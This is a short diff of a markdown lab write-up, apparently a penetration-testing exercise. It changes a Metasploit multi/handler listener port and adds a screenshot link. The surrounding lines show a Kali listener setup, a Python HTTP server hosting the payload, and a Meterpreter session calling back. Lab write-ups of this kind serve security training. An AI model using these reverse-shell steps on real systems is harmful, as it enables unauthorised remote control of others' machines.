@@ -120,7 +120,7 @@ match the payload
 then bind it to your kali
 
 `msf6 exploit(multi/handler) > set LHOST <Your_Kali_IP>
-msf6 exploit(multi/handler) > set LPORT 4444
+msf6 exploit(multi/handler) > set LPORT 5555
 `
 
 and run it
@@ -351,7 +351,7 @@ python3 -m http.server 80
 After completing the required lab security configuration, the payload was executed and a Meterpreter session connected back to Kali.
 
 **Screenshot:**  
-[INSERT METERPRETER CONNECTION SCREENSHOT HERE]
+<img width="419" height="70" alt="image" src="https://github.com/user-attachments/assets/c98c1d12-5ee8-4ceb-a371-e96656e1b79b" />
 
 ---
 
